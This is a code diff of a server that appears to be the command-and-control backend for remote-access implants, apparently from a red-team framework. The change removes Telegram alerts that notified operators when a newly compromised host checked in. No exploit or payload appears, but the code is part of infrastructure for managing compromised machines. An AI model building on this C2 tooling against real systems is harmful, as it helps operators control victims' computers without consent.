@@ -19,30 +19,6 @@ const fastify = Fastify({
 //read .env file for API_KEY entry
 const API_KEY = process.env.API_KEY
 const SOCKET_KEY = process.env.SOCKET_KEY
-async function telegram_notify(bot_token, chat_id, text) {
-  if (!bot_token || !chat_id) return
-  try {
-    await fetch(`https://api.telegram.org/bot${bot_token}/sendMessage`, {
-      method: 'POST',
-      headers: { 'Content-Type': 'application/json' },
-      body: JSON.stringify({ chat_id, text, parse_mode: 'Markdown' }),
-    })
-  } catch (_) {}
-}
-
-async function telegram_notify_all(imp_id, text) {
-  const rows = db.prepare(`
-    SELECT u.telegram_bot_token, u.telegram_chat_id
-    FROM users u
-    WHERE u.telegram_bot_token IS NOT NULL AND u.telegram_chat_id IS NOT NULL
-      AND (u.is_admin = 1 OR EXISTS (
-        SELECT 1 FROM user_implants ui WHERE ui.user_id = u.id AND ui.imp_id = ?
-      ))
-  `).all(imp_id)
-  for (const row of rows) {
-    telegram_notify(row.telegram_bot_token, row.telegram_chat_id, text)
-  }
-}
 
 //authentication hook
 fastify.addHook('preHandler', (req, reply, done) => {
@@ -243,12 +219,9 @@ stager_components_setup.run()
 // Users table — one row per operator, each with their own api_key
 db.prepare(`
   CREATE TABLE IF NOT EXISTS users (
-    id                  TEXT PRIMARY KEY,
-    username            TEXT UNIQUE NOT NULL,
-    api_key             TEXT UNIQUE NOT NULL,
-    is_admin            INTEGER NOT NULL DEFAULT 0,
-    telegram_bot_token  TEXT,
-    telegram_chat_id    TEXT
+    id       TEXT PRIMARY KEY,
+    username TEXT UNIQUE NOT NULL,
+    api_key  TEXT UNIQUE NOT NULL
   )
 `).run()
 
@@ -260,11 +233,6 @@ db.prepare(`
     PRIMARY KEY (user_id, imp_id)
   )
 `).run()
-
-// Migrate existing users table: add columns if they don't exist yet
-for (const col of ['is_admin INTEGER NOT NULL DEFAULT 0', 'telegram_bot_token TEXT', 'telegram_chat_id TEXT']) {
-  try { db.prepare(`ALTER TABLE users ADD COLUMN ${col}`).run() } catch (_) {}
-}
 
 // Initialise engagement logger (creates logs table if absent)
 init_logger()
@@ -735,7 +703,6 @@ fastify.route({
       let last_seen = first_seen
       new_rat.run({ rat_id, imp_id, domain, host, user, first_seen, last_seen })
       log_event('RAT_NEW', `New implant: ${user}@${host} (${domain})`, rat_id, imp_id, { imp_id, host, user, domain })
-      telegram_notify_all(imp_id, `🌑 *New rat checked in*\n\`${user}@${host}\` (${domain})\nImp: \`${imp_id}\``)
       //emit new_rat event
       fastify.io.emit('new_rat', { id: rat_id, imp_id: imp_id, domain: domain, host: host, user: user, first_seen: first_seen, last_seen: last_seen })
       reply.type('text/plain').send('')
@@ -1691,32 +1658,6 @@ fastify.route({
     if (!user) { reply.code(404).send({ error: 'user not found' }); return }
     const result = db.prepare(`DELETE FROM user_implants WHERE user_id = ? AND imp_id = ?`).run(user.id, req.params.imp_id)
     reply.send({ revoked: result.changes > 0 })
-  }
-})
-
-// PUT /api/me/telegram — save Telegram bot token + chat ID for the current user
-fastify.route({
-  method: ['PUT'],
-  url: '/api/me/telegram',
-  handler: async function (req, reply) {
-    if (!req.currentUser) return reply.code(401).send({ error: 'Unauthorized' })
-    const { bot_token, chat_id } = req.body || {}
-    if (!bot_token || !chat_id) return reply.code(400).send({ error: 'bot_token and chat_id required' })
-    db.prepare(`UPDATE users SET telegram_bot_token = ?, telegram_chat_id = ? WHERE id = ?`)
-      .run(bot_token, chat_id, req.currentUser.id)
-    reply.send({ ok: true })
-  }
-})
-
-// DELETE /api/me/telegram — clear Telegram config for the current user
-fastify.route({
-  method: ['DELETE'],
-  url: '/api/me/telegram',
-  handler: async function (req, reply) {
-    if (!req.currentUser) return reply.code(401).send({ error: 'Unauthorized' })
-    db.prepare(`UPDATE users SET telegram_bot_token = NULL, telegram_chat_id = NULL WHERE id = ?`)
-      .run(req.currentUser.id)
-    reply.send({ ok: true })
   }
 })
 
